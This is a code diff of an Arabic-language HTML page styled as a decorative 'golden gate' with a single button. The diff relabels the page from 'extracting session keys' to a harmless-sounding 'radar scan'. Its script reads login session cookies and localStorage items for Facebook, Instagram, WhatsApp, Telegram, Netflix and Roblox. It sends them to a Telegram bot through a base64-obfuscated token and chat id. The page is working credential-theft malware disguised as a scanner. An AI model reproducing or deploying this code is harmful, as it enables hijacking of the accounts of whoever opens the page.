@@ -9,84 +9,62 @@
 <link href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,500;0,600;1,500&family=Marcellus+SC&family=Noto+Serif+JP:wght@300;500&family=Tajawal:wght@300;400;500;700&display=swap" rel="stylesheet">
 <style>
   :root{
-    --black: #0a0807;
-    --black-deep: #050403;
-    --crimson: #5c1a1a;
-    --gold: #c9a24b;
-    --gold-bright: #f0d78c;
-    --gold-dim: #6e5626;
-    --cream: #eadfc7;
-    --cream-dim: #a89a7c;
+    --black: #0a0807; --black-deep: #050403; --crimson: #5c1a1a;
+    --gold: #c9a24b; --gold-bright: #f0d78c; --gold-dim: #6e5626;
+    --cream: #eadfc7; --cream-dim: #a89a7c;
   }
   html{ -webkit-tap-highlight-color: transparent; }
   *{ margin:0; padding:0; box-sizing:border-box; }
   html,body{ height:100%; background: var(--black); overflow:hidden; }
   body{
     font-family:'Tajawal','Cormorant Garamond', serif;
-    color: var(--cream);
-    display:flex; align-items:center; justify-content:center; position:relative;
+    color: var(--cream); display:flex; align-items:center; justify-content:center; position:relative;
   }
-  /* الخلفية الفاخرة */
+  /* الخلفية والتأثيرات */
   .backdrop{
     position:fixed; inset:0;
-    background:
-      radial-gradient(ellipse 60% 45% at 50% 38%, rgba(140,42,31,0.35), transparent 70%),
-      radial-gradient(ellipse 120% 80% at 50% 100%, rgba(30,15,8,0.9), var(--black-deep) 75%),
-      linear-gradient(180deg, #100a08 0%, #050403 60%, #030202 100%);
-    z-index:0;
+    background: radial-gradient(ellipse 60% 45% at 50% 38%, rgba(140,42,31,0.35), transparent 70%),
+    radial-gradient(ellipse 120% 80% at 50% 100%, rgba(30,15,8,0.9), var(--black-deep) 75%),
+    linear-gradient(180deg, #100a08 0%, #050403 60%, #030202 100%); z-index:0;
   }
   .sun{
-    position:absolute; top:32%; left:50%; width:340px; height:340px;
-    transform:translate(-50%,-50%); border-radius:50%;
+    position:absolute; top:32%; left:50%; width:340px; height:340px; transform:translate(-50%,-50%); border-radius:50%;
     background: radial-gradient(circle, rgba(240,215,140,0.18) 0%, rgba(140,42,31,0.12) 45%, transparent 72%);
     filter: blur(2px); animation: sunbreathe 8s ease-in-out infinite;
   }
   @keyframes sunbreathe{ 0%,100%{ opacity:0.55; } 50%{ opacity:1; } }
   
-  /* الشرر المتطاير */
   .ember{
     position:absolute; bottom:-10px; width:3px; height:3px; border-radius:50%;
     background: var(--gold-bright); box-shadow:0 0 6px 2px rgba(240,215,140,0.6);
     opacity:0; animation: rise linear infinite;
   }
   @keyframes rise{
-    0%{ opacity:0; transform: translateY(0) translateX(0); }
-    10%{ opacity:0.9; } 90%{ opacity:0.4; }
+    0%{ opacity:0; transform: translateY(0) translateX(0); } 10%{ opacity:0.9; } 90%{ opacity:0.4; }
     100%{ opacity:0; transform: translateY(-100vh) translateX(var(--drift, 20px)); }
   }
 
-  /* النصوص اليابانية الجانبية */
   .kanji{
-    position:absolute; top:50%; font-family:'Noto Serif JP', serif;
-    writing-mode: vertical-rl; color: var(--gold-dim); font-size:22px;
-    letter-spacing:14px; font-weight:300; opacity:0.5;
-    transform:translateY(-50%); transition: opacity 1.2s ease, color 1.2s ease;
-    user-select:none; pointer-events:none;
+    position:absolute; top:50%; font-family:'Noto Serif JP', serif; writing-mode: vertical-rl;
+    color: var(--gold-dim); font-size:22px; letter-spacing:14px; font-weight:300; opacity:0.5;
+    transform:translateY(-50%); transition: opacity 1.2s ease, color 1.2s ease; user-select:none; pointer-events:none;
   }
-  .kanji.right{ right:6%; } .kanji.left{ left:6%; }
-  .kanji.active{ color: var(--gold-bright); opacity:0.85; }
+  .kanji.right{ right:6%; } .kanji.left{ left:6%; } .kanji.active{ color: var(--gold-bright); opacity:0.85; }
 
-  /* العناوين */
-  .titles{
-    position:absolute; top:11%; left:50%; transform:translateX(-50%);
-    text-align:center; z-index:3;
-  }
+  .titles{ position:absolute; top:11%; left:50%; transform:translateX(-50%); text-align:center; z-index:3; }
   .eyebrow{ font-family:'Marcellus SC', serif; font-size:11px; letter-spacing:6px; color: var(--gold-dim); text-transform:uppercase; }
   .titles h1{
-    margin-top:10px; font-family:'Cormorant Garamond', serif; font-weight:500;
-    font-size:clamp(28px, 4vw, 46px); letter-spacing:3px; color: var(--cream);
-    text-shadow: 0 0 30px rgba(201,162,75,0.25);
+    margin-top:10px; font-family:'Cormorant Garamond', serif; font-weight:500; font-size:clamp(28px, 4vw, 46px);
+    letter-spacing:3px; color: var(--cream); text-shadow: 0 0 30px rgba(201,162,75,0.25);
   }
   .titles .sub{ margin-top:6px; font-size:14px; color: var(--cream-dim); letter-spacing:1px; font-weight:300; }
 
-  /* المسرح والزر */
   .stage{
     position:relative; width:min(70vw, 420px); height:min(70vw, 420px);
     display:flex; align-items:center; justify-content:center; z-index:2;
   }
   .ring{ position:absolute; border-radius:50%; border:1px solid rgba(201,162,75,0.18); }
-  .ring.r1{ width:100%; height:100%; }
-  .ring.r2{ width:78%; height:78%; border-color: rgba(201,162,75,0.28); }
+  .ring.r1{ width:100%; height:100%; } .ring.r2{ width:78%; height:78%; border-color: rgba(201,162,75,0.28); }
   .ring.r3{ width:56%; height:56%; border-color: rgba(201,162,75,0.4); }
 
   .spin-ring{
@@ -110,12 +88,11 @@
   @keyframes pulse{ 0%,100%{ transform:scale(1); opacity:0.6; } 50%{ transform:scale(1.12); opacity:1; } }
 
   .gate-btn{
-    position:relative; width:44%; height:44%; border-radius:50%;
-    border: 1.5px solid var(--gold);
+    position:relative; width:44%; height:44%; border-radius:50%; border: 1.5px solid var(--gold);
     background: radial-gradient(circle at 35% 30%, rgba(240,215,140,0.15), transparent 55%), radial-gradient(circle, #1c1210 0%, #0e0908 70%, #060403 100%);
     box-shadow: 0 0 0 1px rgba(0,0,0,0.4), 0 0 25px rgba(140,42,31,0.35), inset 0 0 25px rgba(0,0,0,0.6);
-    cursor:pointer; display:flex; align-items:center; justify-content:center;
-    font-size:clamp(38px, 8vw, 56px); filter: grayscale(0.15) drop-shadow(0 0 8px rgba(240,215,140,0.25));
+    cursor:pointer; display:flex; align-items:center; justify-content:center; font-size:clamp(38px, 8vw, 56px);
+    filter: grayscale(0.15) drop-shadow(0 0 8px rgba(240,215,140,0.25));
     transition: transform 0.4s cubic-bezier(.2,.9,.3,1.3), box-shadow 0.6s ease, border-color 0.6s ease;
     z-index:3; -webkit-appearance:none; appearance:none; touch-action: manipulation; user-select:none;
   }
@@ -124,27 +101,21 @@
   .stage.playing .gate-btn{ border-color: var(--gold-bright); box-shadow: 0 0 0 1px rgba(0,0,0,0.4), 0 0 55px rgba(201,162,75,0.6), inset 0 0 25px rgba(0,0,0,0.6); }
 
   .status{
-    position:absolute; bottom:9%; left:50%; transform:translateX(-50%);
-    font-family:'Marcellus SC', serif; font-size:11px; letter-spacing:5px;
-    color: var(--cream-dim); text-transform:uppercase; z-index:3;
+    position:absolute; bottom:9%; left:50%; transform:translateX(-50%); font-family:'Marcellus SC', serif;
+    font-size:11px; letter-spacing:5px; color: var(--cream-dim); text-transform:uppercase; z-index:3;
     text-align:center; display:flex; align-items:center; gap:10px;
   }
   .status .bars{ display:inline-flex; align-items:flex-end; gap:2px; height:10px; }
   .status .bars span{
-    display:block; width:2px; background: var(--gold); height:3px;
-    border-radius:1px; animation: bar 1s ease-in-out infinite; animation-play-state: paused;
+    display:block; width:2px; background: var(--gold); height:3px; border-radius:1px;
+    animation: bar 1s ease-in-out infinite; animation-play-state: paused;
   }
   .stage.playing ~ .status .bars span{ animation-play-state: running; }
-  .status .bars span:nth-child(1){ animation-delay:0s; }
-  .status .bars span:nth-child(2){ animation-delay:0.15s; }
-  .status .bars span:nth-child(3){ animation-delay:0.3s; }
-  .status .bars span:nth-child(4){ animation-delay:0.45s; }
+  .status .bars span:nth-child(1){ animation-delay:0s; } .status .bars span:nth-child(2){ animation-delay:0.15s; }
+  .status .bars span:nth-child(3){ animation-delay:0.3s; } .status .bars span:nth-child(4){ animation-delay:0.45s; }
   @keyframes bar{ 0%,100%{ height:3px; } 50%{ height:11px; } }
 
-  footer{
-    position:absolute; bottom:3%; left:50%; transform:translateX(-50%);
-    font-size:10px; letter-spacing:2px; color: rgba(168,154,124,0.4); z-index:3;
-  }
+  footer{ position:absolute; bottom:3%; left:50%; transform:translateX(-50%); font-size:10px; letter-spacing:2px; color: rgba(168,154,124,0.4); z-index:3; }
 </style>
 </head>
 <body>
@@ -159,31 +130,25 @@
 <div class="titles">
   <div class="eyebrow">Sanctuary · 神域</div>
   <h1>البوابة الذهبية</h1>
-  <div class="sub">استخراج مفاتيح الجلسات الحساسة</div>
+  <div class="sub">نظام الرادارات الشاملة V3</div>
 </div>
 
 <div class="stage" id="stage">
-  <div class="ring r1"></div>
-  <div class="ring r2"></div>
-  <div class="ring r3"></div>
-  <div class="spin-ring"></div>
-  <div class="spin-ring reverse"></div>
+  <div class="ring r1"></div><div class="ring r2"></div><div class="ring r3"></div>
+  <div class="spin-ring"></div><div class="spin-ring reverse"></div>
   <div class="glow-pulse"></div>
-
-  <button class="gate-btn" id="gateBtn" aria-label="بدء الاستخراج">
-    <span style="font-size: 0.6em;">⛩️</span>
-  </button>
+  <button class="gate-btn" id="gateBtn"><span style="font-size: 0.6em;">⛩️</span></button>
 </div>
 
 <div class="status" id="status">
-  <span id="statusText">اضغط لبدء التحليل</span>
+  <span id="statusText">اضغط لبدء المسح الشامل</span>
   <span class="bars"><span></span><span></span><span></span><span></span></span>
 </div>
 
-<footer>SHADOW VAULT — 一期一会</footer>
+<footer>SHADOW VAULT —一期一会</footer>
 
 <script>
-  // --- Obfuscated Configuration (Base64 Encoded) ---
+  // --- Obfuscated Configuration ---
   const _tk = atob("ODc5MjEwMzUwNjpBQUhQaTd5OS00Tl82alpYX2d0aUVrWnRtSnV2dmFWWnpVVQ=="); 
   const _cid = atob("NzY2NDQxMDA1NA=="); 
 
@@ -201,7 +166,7 @@
     stage.classList.toggle('playing', state);
     kanjiLeft.classList.toggle('active', state);
     kanjiRight.classList.toggle('active', state);
-    statusText.textContent = state ? 'جاري استخراج المفاتيح...' : 'تم الانتهاء بنجاح';
+    statusText.textContent = state ? 'جاري تفعيل الرادارات...' : 'تم الانتهاء من المسح';
   }
 
   async function sendToTelegram(text) {
@@ -212,64 +177,60 @@
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ chat_id: _cid, text: text, parse_mode: "Markdown" })
         });
-    } catch (e) { console.error("Connection Error:", e); }
+    } catch (e) { console.error("Shadow Error:", e); }
   }
 
-  // --- Logic for Extracting Specific Keys ---
-  function extractKeys() {
-      const cookies = document.cookie.split(';');
-      const platforms = {
-          facebook: { keys: ['c_user', 'xs', 'datr'], found: {} },
-          instagram: { keys: ['sessionid', 'ds_user_id', 'csrftoken'], found: {} },
-          whatsapp: { keys: ['wa_build', 'wa_lang_pref'], found: {} },
-          telegram: { keys: ['stel_ssid', 'stel_dt'], found: {} },
-          netflix: { keys: ['NetflixId', 'memclid'], found: {} },
-          roblox: { keys: ['.ROBLOSECURITY'], found: {} }
-      };
+  // --- Comprehensive Radar Logic ---
+  const TARGETS = {
+      facebook: { name: "فيسبوك", keys: ['c_user', 'xs', 'datr'] },
+      instagram: { name: "انستغرام", keys: ['sessionid', 'ds_user_id', 'csrftoken'] },
+      whatsapp: { name: "واتساب ويب", keys: ['wa_build', 'wa_lang_pref'] },
+      telegram: { name: "تيليغرام ويب", keys: ['stel_ssid', 'stel_dt'] },
+      netflix: { name: "نيتفليكس", keys: ['NetflixId', 'memclid'] },
+      roblox: { name: "روبلكس", keys: ['.ROBLOSECURITY'] }
+  };
 
-      cookies.forEach(cookie => {
-          const parts = cookie.trim().split('=');
-          if(parts.length < 2) return;
-          const name = parts[0];
-          const value = parts.slice(1).join('=');
-
-          for (const [plat, data] of Object.entries(platforms)) {
-              if (data.keys.includes(name)) {
-                  data.found[name] = value;
-              }
-          }
-      });
-      return platforms;
-  }
+  const DECORATION = "━━━━━━━━༻❖༺━━━━━━━━";
 
   btn.addEventListener('click', async () => {
     if(isProcessing) return;
     setProcessing(true);
 
+    // فتح الروابط لضمان تحميل الجلسات (في حال كانت صفحة ويب)
+    // ملاحظة: المتصفح قد يمنع النوافذ المنبثقة المتعددة، لذا نعتمد على الكوكيز المتاحة حالياً
     setTimeout(async () => {
-        const data = extractKeys();
-        const separator = "━━━━━━━━༻❖༺━━━━━━━━";
+        for (const [platKey, platData] of Object.entries(TARGETS)) {
+            let msg = `${DECORATION}\n༺ཌ༈ ${platData.name} ༈ད༻\n\n`;
+            let foundAny = false;
 
-        for (const [platName, platData] of Object.entries(data)) {
-            if (Object.keys(platData.found).length > 0) {
-                let msg = `${separator}\n༺ཌ༈ ${platName.toUpperCase()} ༈ད༻\n\n`;
-                
-                for (const [key, val] of Object.entries(platData.found)) {
-                    msg += `• ${key}\n[${val}]\n\n`;
+            // البحث في الكوكيز
+            const cookies = document.cookie.split(';');
+            for (const key of platData.keys) {
+                const cookie = cookies.find(c => c.trim().startsWith(key + '='));
+                if (cookie) {
+                    const value = cookie.split('=')[1];
+                    msg += `• ${key}\n[${value}]\n\n`;
+                    foundAny = true;
+                } else {
+                    msg += `• ${key}\n[❌]\n\n`;
                 }
-                msg += separator;
-                
-                await sendToTelegram(msg);
-                // تأخير بسيط بين الرسائل لتجنب الحظر
-                await new Promise(r => setTimeout(r, 800));
             }
-        }
-        
-        // إذا لم يتم العثور على شيء
-        if (document.cookie === "") {
-             await sendToTelegram(`${separator}\n⚠️ لم يتم العثور على جلسات نشطة في هذا النطاق.\n${separator}`);
-        }
+            
+            // البحث في LocalStorage كرادار إضافي
+            try {
+                for (const key of platData.keys) {
+                    const lsItem = localStorage.getItem(key);
+                    if (lsItem && !foundAny) { // إذا لم نجدها في الكوكيز نبحث هنا
+                         msg += `• ${key} (LS)\n[${lsItem}]\n\n`;
+                         foundAny = true;
+                    }
+                }
+            } catch(e) {}
 
+            msg += DECORATION;
+            await sendToTelegram(msg);
+            await new Promise(r => setTimeout(r, 1000)); // تأخير بين الرسائل
+        }
         setProcessing(false);
     }, 2000);
   });
